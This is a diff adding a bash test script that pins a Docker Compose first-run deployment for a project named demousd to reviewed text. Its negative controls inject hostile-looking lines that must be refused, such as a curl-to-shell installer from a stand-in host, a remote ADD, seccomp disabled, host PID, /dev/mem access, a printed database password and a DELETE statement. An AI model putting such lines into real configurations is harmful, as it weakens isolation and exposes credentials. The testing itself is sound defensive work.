@@ -1,0 +1,1183 @@
+#!/usr/bin/env bash
+# First-run packaging checks. Synthetic public values only: no
+# handoff, secret, database, chain, key or real host input directory is used or created.
+#   --static   no Docker: view, recipe and wrapper drift with negative controls, local refusals.
+#   (default)  static, then container checks of demousd-first-run:$FIRST_RUN_ID.
+#   --build    static, build that tag from the generated view, then container checks.
+# Container checks use /var/run/docker.sock and the docker CLI on the system PATH with an empty
+# private HOME and DOCKER_CONFIG: no caller configuration, context or credential is read. Compose
+# and Buildx load only from the reviewed install directories in `plugin_directories` below.
+set -euo pipefail
+cd "$(dirname "$0")/.."
+usage() {
+  echo 'Usage: deploy/test-first-run-package [--static|--build]' >&2
+  exit 64
+}
+[[ $# -le 1 ]] || usage
+case ${1:-} in
+  --static | --build | '') ;;
+  *) usage ;;
+esac
+mode=${1:-host}
+umask 077
+tmp=$(mktemp -d "${TMPDIR:-/tmp}/demousd-first-run-test.XXXXXXXX")
+trap 'rm -rf -- "$tmp"' EXIT
+fail() {
+  printf 'First-run package check failed: %s\n' "$1" >&2
+  exit 1
+}
+note() { printf '%s\n' "$1"; }
+has() { grep -Fxq -- "$2" <<< "$1"; }
+
+# A service block ends at the next service or top-level key; a section at the next top-level key.
+service_block() {
+  awk -v start="  $2:" '$0 == start { on = 1; print; next }
+    on && (/^[^ ]/ || /^  [^ #]/) { exit } on { print }' "$1"
+}
+section() {
+  awk -v start="$2" '$0 == start { on = 1; print; next } on && /^[^ ]/ { exit } on { print }' "$1"
+}
+
+# One wrapper case branch, from its label to its first `;;`.
+branch() {
+  awk -v start="    $2)" '$0 == start { on = 1 } on { print } on && $0 == "      ;;" { exit }' "$1"
+}
+
+# Static: the view the wrapper writes, derived from deploy/first-run, against compose.yaml.
+bash -n deploy/compose || fail 'wrapper syntax'
+sed -n "/^  cat <<'YAML'\$/,/^YAML\$/p" deploy/compose | sed '1d;$d' > "$tmp/view.yaml"
+view=$tmp/view.yaml
+[[ -s $view ]] || fail 'view extraction'
+joined=$(awk '/\\$/ { sub(/\\$/, ""); printf "%s", $0; next } { print }' deploy/first-run)
+phase='node --import tsx deploy/runtime/first-run\.ts'
+signer='setpriv --reuid=node --regid=node --clear-groups --no-new-privs'
+stages=$(sed -n "s|^timeout \([0-9][0-9]*\) .*$phase \([a-z][a-z]*\)\$|\2 \1|p" <<< "$joined")
+[[ $(cut -d' ' -f1 <<< "$stages" | tr '\n' ' ') == 'prepare issue complete ' ]] ||
+  fail 'canonical phase order'
+has "$joined" 'test "$#" -eq 0' || fail 'canonical argument refusal'
+grep -Eq "^timeout [0-9]+ $signer +$phase issue\$" <<< "$joined" ||
+  fail 'canonical signing identity'
+[[ $(grep -Ec "^timeout [0-9]+ $phase (prepare|complete)\$" <<< "$joined") == 2 ]] ||
+  fail 'canonical owner phases'
+seconds_for() { awk -v name="$1" '$1 == name { print $2 }' <<< "$stages"; }
+
+for stage in prepare issue complete; do
+  block=$(service_block "$view" "first-run-$stage")
+  has "$block" '    <<: *first-run' || fail "$stage shared limits"
+  line="    entrypoint: [timeout, '$(seconds_for "$stage")', node, --import, tsx,"
+  has "$block" "$line deploy/runtime/first-run.ts, $stage]" ||
+    fail "$stage entry differs from deploy/first-run"
+  case $stage in
+    prepare) user='0:0' secrets='[migrator]' groups='' keys=5 ;;
+    issue) user='1000:1000' secrets='[service, issuer]' groups='' keys=5 ;;
+    complete) user='0:0' secrets='[service, migrator]' groups="['999']" keys=6 ;;
+  esac
+  has "$block" "    user: '$user'" || fail "$stage user"
+  has "$block" "    secrets: $secrets" || fail "$stage secrets"
+  if [[ -n $groups ]]; then
+    has "$block" "    group_add: $groups" || fail "$stage groups"
+  elif grep -q group_add <<< "$block"; then
+    fail "$stage groups"
+  fi
+
+  # Nothing else may widen the shared one-shot anchor for a stage.
+  [[ $(grep -cv '^ *#' <<< "$block") == "$keys" ]] || fail "$stage extra keys"
+done
+
+# The shared one-shot anchor, exactly: any added key (pid, devices, volumes_from, a short volume,
+# a seccomp or other security option) or changed value is refused. Comments are not compared.
+anchor_text() {
+  cat << 'ANCHOR'
+x-first-run: &first-run
+  profiles: [first-run]
+  restart: 'no'
+  image: demousd-first-run:${FIRST_RUN_ID:?set unique reviewed first-run build tag}
+  pull_policy: never
+  init: true
+  read_only: true
+  pids_limit: 128
+  security_opt:
+    - 'no-new-privileges:true'
+  ulimits:
+    core: 0
+  logging:
+    driver: none
+  cpus: 1.5
+  mem_limit: 768m
+  tmpfs:
+    - /tmp:size=64m,noexec,nosuid,nodev
+  cap_drop: [ALL]
+  environment:
+    RP_ID: ${RP_ID:?set public RP hostname}
+    ORIGIN: ${ORIGIN:?set exact HTTPS origin}
+    SEED_SPONSOR: ${SEED_SPONSOR:?set independently confirmed sponsor address}
+    FIRST_RUN_CONFIG_SHA256: ${FIRST_RUN_CONFIG_SHA256:?set trusted preseed-config.json digest}
+    FIRST_RUN_PREFLIGHT_SHA256: ${FIRST_RUN_PREFLIGHT_SHA256:?set trusted preflight.json digest}
+  networks:
+    edge: { gw_priority: 1 }
+    ledger: {}
+  volumes:
+    - type: bind
+      source: /etc/demousd/first-run
+      target: /run/first-run
+      read_only: true
+      bind: { create_host_path: false }
+ANCHOR
+}
+reviewed_anchor=$(anchor_text)
+anchor_refusal() {
+  local shared
+  shared=$(section "$1" 'x-first-run: &first-run' | grep -v '^ *#' || true)
+  [[ $shared == "$reviewed_anchor" ]] || echo 'shared stage settings'
+}
+reason=$(anchor_refusal "$view")
+[[ -z $reason ]] || fail "$reason"
+forbidden='ports:|expose:|cap_add|privileged|/run/demousd/(sponsor|admin)|MANIFEST_SHA256'
+forbidden+='|VITE_DEMOUSD|SPONSOR_|deploy-contract|deploy/start|release\.env|DATABASE_URL'
+forbidden+='|--mount|type=secret|^ *(ARG|USER) '
+if grep -Eq "$forbidden" "$view"; then
+  fail 'view references a listener, release input, other credential or build secret'
+fi
+
+# Quote both sides: an unquoted right side of == is a glob pattern.
+[[ "$(service_block compose.yaml db)" == "$(service_block "$view" db)" ]] || fail 'db differs'
+for name in 'x-limits: &limits' 'networks:'; do
+  [[ "$(section compose.yaml "$name")" == "$(section "$view" "$name")" ]] || fail "$name differs"
+done
+declared=$(section "$view" 'secrets:' | sed 1d)
+[[ $(sed -n 's/^  \([a-z]*\): .*/\1/p' <<< "$declared" | sort | tr '\n' ' ') == \
+  'bootstrap issuer migrator service ' ]] || fail 'view secrets'
+while IFS= read -r line; do
+  has "$(cat compose.yaml)" "$line" || fail "secret file differs: $line"
+done <<< "$declared"
+
+# Exact reviewed operator image. infra/container/lint.py cannot see this inline recipe, so apply
+# its normalization: refuse parser directives and comment continuations, join continued lines,
+# drop comments and blank lines, then compare every step of both stages. Compose turns `$$` into
+# `$`; any other `$` would be interpolated, so it is refused before normalization.
+base=$(sed -n '1s/^FROM \(node:[^ ]*\) AS build$/\1/p' Dockerfile)
+[[ -n $base ]] || fail 'Dockerfile base'
+probe="test \"\$(node --import tsx deploy/runtime/first-run.ts 2>&1)\""
+probe+=" = 'First run refused: arguments'"
+
+# Heredocs sit in functions: Bash 3.2 misparses `)` inside a heredoc within `$(...)`.
+recipe_text() {
+  cat << RECIPE
+FROM $base AS source
+WORKDIR /app
+COPY package*.json ./
+RUN npm ci --no-audit --no-fund
+COPY . .
+FROM $base
+WORKDIR /app
+COPY --from=source /app/node_modules ./node_modules
+COPY --from=source /app/package.json /app/tsconfig.json ./
+COPY --from=source /app/web ./web
+COPY --from=source /app/server ./server
+COPY --from=source /app/shared ./shared
+COPY --from=source /app/db ./db
+COPY --from=source /app/chain ./chain
+COPY --from=source /app/deploy ./deploy
+RUN --network=none $probe && command -v timeout >/dev/null
+ENV NODE_ENV=production npm_config_offline=true npm_config_cache=/tmp/npm
+ENTRYPOINT ["node", "--import", "tsx", "deploy/runtime/first-run.ts"]
+RECIPE
+}
+reviewed_recipe=$(recipe_text)
+
+# Everything else in the builder service, comments omitted.
+builder_text() {
+  cat << 'BUILDER'
+  first-run-image:
+    profiles: [first-run-build]
+    image: demousd-first-run:${FIRST_RUN_ID:?set unique reviewed first-run build tag}
+    build:
+      context: .
+      dockerfile_inline: |
+    network_mode: none
+    restart: 'no'
+    read_only: true
+    cap_drop: [ALL]
+    logging:
+      driver: none
+BUILDER
+}
+reviewed_builder=$(builder_text)
+[[ "$(sed -n 2,5p Dockerfile)" == "$(sed -n 2,5p <<< "$reviewed_recipe")" ]] ||
+  fail 'operator image build steps differ from Dockerfile'
+[[ "$(grep '^ENV ' Dockerfile)" == "$(grep '^ENV ' <<< "$reviewed_recipe")" ]] ||
+  fail 'operator image environment differs from Dockerfile'
+for directory in web server shared db chain deploy; do
+  has "$(cat Dockerfile)" "COPY --from=build /app/$directory ./$directory" ||
+    fail 'app runtime copy'
+  has "$reviewed_recipe" "COPY --from=source /app/$directory ./$directory" ||
+    fail "operator image omits $directory"
+done
+
+# Prints the first refusal for the operator image service in view file $1, or nothing.
+builder_refusal() {
+  local block recipe rest steps inline='      dockerfile_inline: |'
+  block=$(service_block "$1" first-run-image)
+  rest=$(INLINE=$inline awk 'inside && ($0 == "" || /^        /) { next }
+    { inside = 0; print } $0 == ENVIRON["INLINE"] { inside = 1 }' <<< "$block" |
+    grep -v '^ *#' || true)
+  recipe=$(INLINE=$inline awk 'inside && ($0 == "" || /^        /) { print substr($0, 9); next }
+    { inside = 0 } $0 == ENVIRON["INLINE"] { inside = 1 }' <<< "$block")
+  if [[ $rest != "$reviewed_builder" ]]; then
+    echo 'operator image service'
+  elif [[ $(grep -c dockerfile "$1") != 1 ]]; then
+    echo 'operator image recipe count'
+  elif grep -Eiq '^[[:space:]]*#[[:space:]]*(syntax|escape|check)[[:space:]]*=' <<< "$recipe"; then
+    echo 'operator image parser directive'
+  elif grep -Eq '^[[:space:]]*#.*\\[[:space:]]*$' <<< "$recipe"; then
+    echo 'operator image comment continuation'
+  elif sed 's/\$\$//g' <<< "$recipe" | grep -q '\$'; then
+    echo 'operator image interpolation'
+  else
+    steps=$(sed 's/\$\$/$/g' <<< "$recipe" | awk '{ line = $0; if (joining) sub(/^ +/, "", line) }
+      line ~ / *\\$/ { sub(/ *\\$/, "", line); buffer = buffer line " "; joining = 1; next }
+      { print buffer line; buffer = ""; joining = 0 } END { if (joining) print buffer }' |
+      sed 's/^[[:space:]]*//; s/[[:space:]]*$//' | grep -v -e '^$' -e '^#' || true)
+    [[ $steps == "$reviewed_recipe" ]] || echo 'operator image steps differ from reviewed recipe'
+  fi
+}
+
+# The investigation reader: fixed keys, then exactly the reviewed read-only script below.
+reader_text() {
+  cat << 'READER'
+  first-run-attempt:
+    <<: *first-run
+    user: '1000:1000'
+    networks:
+      ledger: {}
+    secrets: [service]
+    entrypoint:
+      - timeout
+      - '60'
+      - node
+      - --import
+      - tsx
+      - --input-type=module
+      - -e
+      - |
+READER
+}
+reviewed_reader=$(reader_text)
+
+# The whole reviewed script, compared byte for byte after removing the YAML indentation. Its
+# `seed` column is storedAttempt's predicate in server/main/first-run.ts; no signed bytes, row
+# object or credential can be printed without changing this text.
+reader_script_text() {
+  cat << 'SCRIPT'
+let client
+try {
+  const { default: pg } = await import('pg')
+  const { databaseConfig } = await import('./deploy/runtime/config.ts')
+  client = new pg.Client(databaseConfig('service'))
+  client.on('error', () => {})
+  await client.connect()
+  await client.query('BEGIN READ ONLY')
+  const { rows } = await client.query(
+    'SELECT a.network_hash::text AS hash, a.sender::text AS sender,' +
+      ' a.nonce_key::text AS lane, a.nonce::text AS nonce,' +
+      ' extract(epoch FROM a.expires_at)::bigint::text AS valid_before,' +
+      ' a.state, a.closed_at IS NOT NULL AS closed,' +
+      " (i.attempt_id IS NOT NULL AND o.kind = 'corporate_deposit'" +
+      " AND o.request_key = 'corporate-seed-001') IS TRUE AS seed" +
+      ' FROM signed_attempts a LEFT JOIN operations o ON o.id = a.operation_id' +
+      ' LEFT JOIN issuance_attempts i ON i.attempt_id = a.id ORDER BY a.id LIMIT 3',
+  )
+  await client.query('ROLLBACK')
+  for (const row of rows) console.log(JSON.stringify(row))
+  console.log('First run stored attempts: ' + rows.length)
+} catch {
+  console.error('First run attempt read refused')
+  process.exitCode = 1
+} finally {
+  await client?.end().catch(() => {})
+}
+SCRIPT
+}
+reviewed_script=$(reader_script_text)
+reader_script() {
+  service_block "$1" first-run-attempt | awk '$0 == "      - |" { on = 1; next }
+    on && ($0 == "" || /^        /) { print substr($0, 9); next } { on = 0 }'
+}
+reader_refusal() {
+  local keys
+  keys=$(service_block "$1" first-run-attempt | awk '$0 == "      - |" { skip = 1; print; next }
+    skip && ($0 == "" || /^        /) { next } { skip = 0; print }' | grep -v '^ *#' || true)
+  if [[ $keys != "$reviewed_reader" ]]; then
+    echo 'attempt reader service'
+  elif [[ $(reader_script "$1") != "$reviewed_script" ]]; then
+    echo 'attempt reader script differs from reviewed script'
+  fi
+}
+
+# The wrapper alone decides which verbs may create or start the data directory.
+initialize_text() {
+  cat << 'BRANCH'
+    initialize)
+      first_run_volume
+      first_run_secrets
+      "${view[@]}" config --quiet || exit "$?"
+      "${engine[@]}" image inspect postgres:18.7-trixie > /dev/null 2>&1 ||
+        first_run_refuse 'database image'
+      pg_create_parent /srv/demousd/postgres || first_run_refuse 'data directory'
+      set -- "${start[@]}"
+      ;;
+BRANCH
+}
+reviewed_initialize=$(initialize_text)
+database_text() {
+  cat << 'BRANCH'
+    database)
+      first_run_volume
+      first_run_secrets
+      pg_existing /srv/demousd/postgres || first_run_refuse 'existing cluster'
+      set -- "${start[@]}"
+      ;;
+BRANCH
+}
+reviewed_database=$(database_text)
+secrets_text() {
+  cat << 'GUARD'
+first_run_secrets() {
+  local name
+  for name in bootstrap migrator service issuer; do
+    [[ -f /run/demousd/$name && ! -L /run/demousd/$name ]] || first_run_refuse secrets
+  done
+}
+GUARD
+}
+reviewed_secrets=$(secrets_text)
+
+# `phases` lists only running one-off containers of this project, then exits.
+phases_text() {
+  cat << 'PHASES'
+  if [[ $1 == phases ]]; then
+    exec "${engine[@]}" ps --filter label=com.docker.compose.project=demousd \
+      --filter label=com.docker.compose.oneoff=True --format '{{.Names}} {{.Status}}'
+  fi
+PHASES
+}
+reviewed_phases=$(phases_text)
+lines_from() {
+  START=$2 STOP=$3 awk '$0 == ENVIRON["START"] { on = 1 } on { print }
+    on && $0 == ENVIRON["STOP"] { exit }' "$1"
+}
+volume_guard="    bash -c 'set -a && . /etc/demousd/host.env && set +a"
+volume_guard+=" && exec bash deploy/volume live' ||"
+start_flags='--detach --no-build --pull never --no-recreate --wait --wait-timeout 90'
+guard_refusal() {
+  local text
+  text=$(cat "$1")
+  if [[ $(branch "$1" initialize) != "$reviewed_initialize" ]]; then
+    echo 'initialize guards'
+  elif [[ $(branch "$1" database) != "$reviewed_database" ]]; then
+    echo 'database guards'
+  elif ! has "$text" "$volume_guard" || ! has "$text" '    first_run_refuse volume'; then
+    echo 'volume guard'
+  elif ! has "$text" '  [[ $EUID == 0 ]] || first_run_refuse root' ||
+    ! has "$text" '  source deploy/pg-directory'; then
+    echo 'root or data directory guard'
+  elif ! has "$text" "  local start=(up $start_flags db)" ||
+    [[ $(grep -c '"${start\[@\]}"' <<< "$text") != 2 ]] ||
+    [[ $(grep -c ' up ' <<< "$text") != 0 ]]; then
+    echo 'database start paths'
+  elif [[ $(lines_from "$1" 'first_run_secrets() {' '}') != "$reviewed_secrets" ]] ||
+    [[ $(grep -c '^      first_run_secrets$' <<< "$text") != 2 ]]; then
+    echo 'secret file guard'
+  elif [[ $(lines_from "$1" '  if [[ $1 == phases ]]; then' '  fi') != "$reviewed_phases" ]] ||
+    [[ $(grep -c ' ps ' <<< "$text") != 1 ]]; then
+    echo 'phases command'
+  fi
+}
+
+reason=$(builder_refusal "$view")
+[[ -z $reason ]] || fail "$reason"
+reason=$(reader_refusal "$view")
+[[ -z $reason ]] || fail "$reason"
+reason=$(guard_refusal deploy/compose)
+[[ -z $reason ]] || fail "$reason"
+
+# The app's mounts in compose.yaml, exactly: two long-syntax read-only binds of existing host
+# paths with an explicit `create_host_path: false`. Compose 2.40.3 renders false as `bind: {}`,
+# so the source text is the only place the explicit choice is visible. Nothing else names the
+# pool broker relay.
+app_volumes_text() {
+  cat << 'VOLUMES'
+    volumes:
+      - type: bind
+        source: /etc/demousd/public
+        target: /run/deployment
+        read_only: true
+        bind: { create_host_path: false }
+      - type: bind
+        source: /run/demousd-pool-broker
+        target: /run/pool-broker
+        read_only: true
+        bind: { create_host_path: false }
+VOLUMES
+}
+reviewed_app_volumes=$(app_volumes_text)
+app_mount_refusal() {
+  local volumes
+  volumes=$(service_block "$1" app | awk '$0 == "    volumes:" { on = 1; print; next }
+    on && /^    [^ ]/ { exit } on { print }' | grep -v '^ *#' || true)
+  if [[ $volumes != "$reviewed_app_volumes" ]]; then
+    echo 'app mounts in compose.yaml'
+  elif [[ $(grep -v '^ *#' "$1" | grep -c 'demousd-pool-broker') != 1 ]]; then
+    echo 'pool relay outside the app in compose.yaml'
+  fi
+}
+reason=$(app_mount_refusal compose.yaml)
+[[ -z $reason ]] || fail "$reason"
+if grep -v '^ *#' "$view" | grep -q 'demousd-pool-broker'; then fail 'view names the pool relay'; fi
+
+# Executable negative controls: each mutation must change the input and be refused.
+insert_before() {
+  ANCHOR=$1 LINE=$2 awk '$0 == ENVIRON["ANCHOR"] { print ENVIRON["LINE"] } 1' "$3"
+}
+insert_after() {
+  ANCHOR=$1 LINE=$2 awk '1; $0 == ENVIRON["ANCHOR"] { print ENVIRON["LINE"] }' "$3"
+}
+drop_line() { ANCHOR=$1 awk '$0 != ENVIRON["ANCHOR"]' "$2"; }
+drop_after() {
+  ANCHOR=$1 awk 'skip { skip = 0; next } 1; $0 == ENVIRON["ANCHOR"] { skip = 1 }' "$2"
+}
+replace_text() {
+  OLD=$1 NEW=$2 awk '{ at = index($0, ENVIRON["OLD"])
+    if (at) $0 = substr($0, 1, at - 1) ENVIRON["NEW"] substr($0, at + length(ENVIRON["OLD"]))
+    print }' "$3"
+}
+
+# Replaces the first OLD in the lines after the exact line ANCHOR, once.
+replace_next() {
+  ANCHOR=$1 OLD=$2 NEW=$3 awk 'seen && !done && (at = index($0, ENVIRON["OLD"])) {
+      $0 = substr($0, 1, at - 1) ENVIRON["NEW"] substr($0, at + length(ENVIRON["OLD"]))
+      done = 1 }
+    { print } $0 == ENVIRON["ANCHOR"] { seen = 1 }' "$4"
+}
+controls=0
+control() {
+  local checker=$1 source=$2 name=$3
+  shift 3
+  "$@" "$source" > "$tmp/mutated"
+  ! cmp -s "$source" "$tmp/mutated" || fail "negative control did not apply: $name"
+  [[ -n $("$checker" "$tmp/mutated") ]] || fail "negative control passed: $name"
+  controls=$((controls + 1))
+}
+inline='      dockerfile_inline: |'
+entry='        ENTRYPOINT ["node", "--import", "tsx", "deploy/runtime/first-run.ts"]'
+image_control() { control builder_refusal "$view" "$@"; }
+image_control 'syntax directive' insert_after "$inline" '        # syntax=example.invalid/frontend'
+image_control 'escape directive' insert_after "$inline" '        # ESCAPE = `'
+image_control 'check directive' insert_after "$inline" '        #check=skip=all'
+
+# Joined into the next comment, this one changes no step; only the continuation refusal sees it.
+probe_comment='        # The actual entry loads its whole import graph, then refuses before'
+image_control 'comment continuation' insert_before "$probe_comment reading any input." \
+  '        # reviewed \'
+image_control 'remote ADD' insert_before "$entry" '        ADD https://example.invalid/t /t'
+image_control 'piped installer' insert_before "$entry" \
+  '        RUN curl -fsSL https://example.invalid/install | sh'
+image_control 'whole source copy' insert_before "$entry" '        COPY --from=source /app .'
+image_control 'secret environment' insert_before "$entry" '        ENV SECRET=fixture'
+image_control 'build argument' insert_before "$entry" '        ARG KEY'
+image_control 'user' insert_before "$entry" '        USER root'
+image_control 'continued extra command' replace_text '/dev/null' '/dev/null \'
+image_control 'unlocked install' replace_text 'npm ci' 'npm install'
+image_control 'networked probe' replace_text 'RUN --network=none test' 'RUN test'
+image_control 'unescaped interpolation' replace_text '$$(node' '$(node'
+image_control 'builder network' drop_line '    network_mode: none'
+image_control 'builder argument' insert_after '      context: .' '      args: [KEY=1]'
+image_control 'builder secret' insert_after '      context: .' '      secrets: [service]'
+image_control 'second recipe' insert_after '  db:' \
+  '    build: { context: ., dockerfile: Dockerfile.unreviewed }'
+reader_control() { control reader_refusal "$view" "$@"; }
+reader_control 'reader chain network' insert_after '      ledger: {}' '      edge: {}'
+reader_control 'reader migrator' replace_text 'secrets: [service]' 'secrets: [service, migrator]'
+reader_control 'reader root' replace_text "user: '1000:1000'" "user: '0:0'"
+reader_control 'reader writable transaction' replace_text "'BEGIN READ ONLY'" "'BEGIN'"
+reader_control 'reader signed bytes' replace_text 'a.state,' 'a.state, a.signed_bytes,'
+reader_control 'reader credential print' insert_before \
+  '          for (const row of rows) console.log(JSON.stringify(row))' \
+  '          console.log(client.password)'
+reader_control 'reader whole row object' replace_text "'SELECT a.network_hash" \
+  "'SELECT to_jsonb(a), a.network_hash"
+reader_control 'reader all columns' replace_text "' a.state, a.closed_at" \
+  "' a.*, a.state, a.closed_at"
+reader_control 'reader seed predicate' replace_text "'corporate-seed-001'" "'corporate-seed-002'"
+anchor_control() { control anchor_refusal "$view" "$@"; }
+anchor_control 'anchor host pid' insert_after '  init: true' '  pid: host'
+anchor_control 'anchor device' insert_after '  init: true' '  devices: [/dev/mem]'
+anchor_control 'anchor volumes_from' insert_after '  init: true' '  volumes_from: [db]'
+anchor_control 'anchor short volume' insert_after '  volumes:' \
+  '    - /srv/demousd:/srv/demousd'
+anchor_control 'anchor seccomp' insert_after "    - 'no-new-privileges:true'" \
+  "    - 'seccomp:unconfined'"
+anchor_control 'anchor writable handoff' replace_text '      read_only: true' \
+  '      read_only: false'
+anchor_control 'anchor extra environment' insert_after '  environment:' '    EXTRA: public'
+reader_control 'reader extra statement' insert_before "          await client.query('ROLLBACK')" \
+  "          await client.query('DELETE FROM login_challenges')"
+reader_control 'reader error detail' replace_text '} catch {' '} catch (e) { console.error(e)'
+mount_control() { control app_mount_refusal compose.yaml "$@"; }
+relay_source='        source: /run/demousd-pool-broker'
+host_path='create_host_path: false'
+mount_control 'app relay created' replace_next "$relay_source" "$host_path" \
+  'create_host_path: true'
+mount_control 'app relay implicit host path' replace_next "$relay_source" \
+  "bind: { $host_path }" 'bind: {}'
+mount_control 'app relay writable' replace_next "$relay_source" 'read_only: true' \
+  'read_only: false'
+mount_control 'app public created' replace_next '        source: /etc/demousd/public' \
+  "$host_path" 'create_host_path: true'
+relay_comment="      # The pool broker relay's socket and pinned configuration"
+relay_comment+=' (deploy/pool-broker), app only.'
+mount_control 'app short relay mount' insert_before "$relay_comment" \
+  '      - /run/demousd-pool-broker:/run/pool-broker:ro'
+mount_control 'maintenance relay' insert_after '    secrets: [service]' \
+  '    volumes: [/run/demousd-pool-broker:/run/pool-broker:ro]'
+guard_control() { control guard_refusal deploy/compose "$@"; }
+guard_control 'initialize volume guard' drop_after '    initialize)'
+guard_control 'initialize parent guard' drop_line \
+  "      pg_create_parent /srv/demousd/postgres || first_run_refuse 'data directory'"
+guard_control 'database volume guard' drop_after '    database)'
+guard_control 'existing cluster guard' drop_line \
+  "      pg_existing /srv/demousd/postgres || first_run_refuse 'existing cluster'"
+guard_control 'volume refusal ignored' replace_text 'first_run_refuse volume' 'true'
+guard_control 'root guard' drop_line '  [[ $EUID == 0 ]] || first_run_refuse root'
+guard_control 'extra start path' replace_text 'stop) set -- stop db ;;' \
+  'stop) set -- "${start[@]}" ;;'
+guard_control 'unguarded start' replace_text 'stop) set -- stop db ;;' 'stop) set -- up db ;;'
+guard_control 'secret guard removed' drop_line '      first_run_secrets'
+guard_control 'symlinked secret' replace_text ' && ! -L /run/demousd/$name' ''
+guard_control 'database image guard' drop_line \
+  "      \"\${engine[@]}\" image inspect postgres:18.7-trixie > /dev/null 2>&1 ||"
+guard_control 'phases any container' replace_text 'oneoff=True' 'oneoff=False'
+guard_control 'phases any project' replace_text \
+  'ps --filter label=com.docker.compose.project=demousd' 'ps'
+guard_control 'phases all states' replace_text "--format '{{.Names}}" "--all --format '{{.Names}}"
+note "Negative controls refused: $controls."
+
+# The protected app packaging stays as reviewed; the shell entry is outside the build context.
+if grep -q 'first-run' compose.yaml Dockerfile; then fail 'default packaging mentions first run'; fi
+[[ $(tail -n 1 Dockerfile) == 'ENTRYPOINT ["/bin/sh", "deploy/start"]' ]] || fail 'app entry'
+if grep -q '^!deploy/first-run' .dockerignore; then fail 'context admits deploy/first-run'; fi
+if command -v python3 > /dev/null; then
+  python3 infra/container/lint.py > /dev/null || fail 'container policy lint'
+else
+  note 'Skipped: python3 unavailable for infra/container/lint.py.'
+fi
+
+# Wrapper usage and, unless root, refusal before any engine, host check or directory change.
+wrapper_run() {
+  local code=$1 want=$2 got status=0
+  shift 2
+  got=$(bash deploy/compose --first-run "$@" 2>&1) || status=$?
+  [[ $status == "$code" && $got == "$want" ]] || fail "wrapper --first-run $* (exit $status)"
+}
+verbs='config|build|initialize|database|prepare|issue|complete|attempt|phases|stop'
+wrapper_run 64 "Usage: deploy/compose --first-run $verbs"
+wrapper_run 64 "Usage: deploy/compose --first-run $verbs" bogus
+wrapper_run 64 "Usage: deploy/compose --first-run $verbs" prepare extra
+wrapper_run 64 "Usage: deploy/compose --first-run $verbs" initialize database
+if [[ $(id -u) != 0 ]]; then
+  for verb in initialize database attempt phases stop; do
+    wrapper_run 1 'First run wrapper refused: root' "$verb"
+  done
+else
+  note 'Skipped: non-root wrapper refusals (running as root; live verbs are never invoked).'
+fi
+
+# Local process (not container) refusals of the actual entry. An empty environment stops every
+# path at `site` at the latest: no handoff, secret, database or chain is read.
+local_run() {
+  local want=$1 got status=0
+  shift
+  got=$(/usr/bin/env -i PATH="$PATH" HOME="$tmp" "$@" 2>&1) || status=$?
+  [[ $status == 1 && $got == "$want" ]] || fail "local $* (exit $status; output withheld)"
+}
+
+# The reviewed reader query on PGlite as `service`, after every service migration and the runtime
+# grants, in a read-only transaction. The query is taken from the reviewed script pin above, not
+# from the view. A fresh ledger has no attempt, so this proves columns and grants, not a seed row.
+reader_query_text() {
+  cat << 'JS'
+import { readFileSync } from 'node:fs'
+const { pgliteFixture } = await import('./server/main/first-run.test-support.ts')
+const { upgradeLedger } = await import('./deploy/runtime/ledger.ts')
+const { system } = await import('./shared/runtime/index.ts')
+const script = readFileSync(process.env.READER_SCRIPT, 'utf8')
+const start = script.indexOf('await client.query(\n')
+const end = script.indexOf('\n  )\n', start)
+if (start < 0 || end < 0) throw new Error('reader query extraction')
+const parts = script.slice(start, end).match(/'[^']*'|"[^"]*"/g) ?? []
+const sql = parts.map((part) => part.slice(1, -1)).join('')
+if (!sql.startsWith('SELECT ') || !sql.endsWith(' LIMIT 3')) throw new Error('reader query shape')
+const fixture = await pgliteFixture()
+try {
+  await fixture.owner.transaction(async (tx) => {
+    await upgradeLedger(tx, system.files)
+    await tx.exec(readFileSync('deploy/runtime/grants.sql', 'utf8'))
+  })
+  const result = await fixture.db.transaction(async (tx) => {
+    await tx.exec('SET TRANSACTION READ ONLY')
+    return tx.query(sql)
+  })
+  const columns = result.fields.map((field) => field.name).join(' ')
+  console.log(`Reader query columns: ${columns}; rows: ${result.rows.length}`)
+} finally {
+  await fixture.close()
+}
+JS
+}
+reader_columns='hash sender lane nonce valid_before state closed seed'
+pglite=node_modules/@electric-sql/pglite
+if command -v node > /dev/null && [[ -x node_modules/.bin/tsx && -d $pglite ]]; then
+  printf '%s\n' "$reviewed_script" > "$tmp/reader.js"
+  queried=$(/usr/bin/env -i PATH="$PATH" HOME="$tmp" READER_SCRIPT="$tmp/reader.js" \
+    node --import tsx --input-type=module -e "$(reader_query_text)" 2>&1) ||
+    fail 'reader query on PGlite (output withheld)'
+  [[ $queried == "Reader query columns: $reader_columns; rows: 0" ]] ||
+    fail 'reader query columns on PGlite'
+else
+  note 'Skipped: node, installed tsx or PGlite unavailable for the reader query.'
+fi
+
+if command -v node > /dev/null && [[ -x node_modules/.bin/tsx ]]; then
+  entry=(node --import tsx deploy/runtime/first-run.ts)
+  local_run 'First run refused: arguments' "${entry[@]}"
+  local_run 'First run refused: arguments' "${entry[@]}" prepare extra
+  local_run 'First run refused: arguments' "${entry[@]}" seed
+  owner=process
+  [[ $(id -u) != 0 ]] || owner=site
+  local_run "First run refused: $owner" "${entry[@]}" prepare
+  local_run "First run refused: $owner" "${entry[@]}" complete
+  if [[ $(id -u) == 1000 ]]; then
+    note 'Skipped: local issue refusal as UID 1000 depends on host /run/secrets.'
+  else
+    local_run 'First run refused: process' "${entry[@]}" issue
+  fi
+  if [[ -e /run/secrets/service ]]; then
+    note 'Skipped: local attempt reader refusal; this host has /run/secrets/service.'
+  else
+    local_run 'First run attempt read refused' node --import tsx --input-type=module \
+      -e "$reviewed_script"
+  fi
+  if command -v timeout > /dev/null; then
+    local_run "First run refused: $owner" sh deploy/first-run
+    local_run '' sh deploy/first-run extra
+  else
+    note 'Skipped: timeout unavailable for local deploy/first-run.'
+  fi
+else
+  note 'Skipped: node or installed tsx unavailable for local entry refusals.'
+fi
+
+# Rendered Compose models. The host renders the view and compose.yaml through one path: one
+# synthetic env file, project directory and name, with interpolation and normalization. Compose's
+# `config --no-interpolate` output is its partially resolved model instead (all profiles, values
+# not normalized), so it is never compared with an interpolated render.
+first_run_env() {
+  printf '%s\n' "FIRST_RUN_ID=$1" RP_ID=demousd.invalid ORIGIN=https://demousd.invalid \
+    SEED_SPONSOR=0x00000000000000000000000000000000000000a1 \
+    "FIRST_RUN_CONFIG_SHA256=$(printf 'a%.0s' {1..64})" \
+    "FIRST_RUN_PREFLIGHT_SHA256=$(printf 'b%.0s' {1..64})"
+}
+
